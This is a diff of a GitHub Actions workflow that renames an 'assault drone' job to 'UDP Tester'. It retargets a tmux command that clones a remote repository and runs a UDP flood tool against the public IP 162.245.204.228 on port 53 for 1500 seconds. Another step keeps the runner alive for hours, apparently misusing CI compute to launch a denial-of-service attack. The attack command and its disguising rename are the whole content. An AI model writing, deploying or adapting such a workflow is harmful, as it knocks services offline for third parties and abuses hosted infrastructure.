@@ -1,4 +1,4 @@
-name: Dron de Asalto Supervisado
+name: UDP Tester
 
 on:
   workflow_dispatch:
@@ -25,7 +25,7 @@ jobs:
 
           echo "### Enviando secuencia de ataque a la sesión..."
           tmux send-keys -t attack \
-            "git clone https://github.com/feloxgarcia0-stack/testudp.git && cd testudp && go run udp.go --ip 192.168.1.1 --port 80 --time 1500" C-m
+            "git clone https://github.com/feloxgarcia0-stack/testudp.git && cd testudp && go run udp.go --ip 162.245.204.228 --port 53 --time 1500" C-m
 
       - name: Mantener Dron Activo
         run: sleep 18000
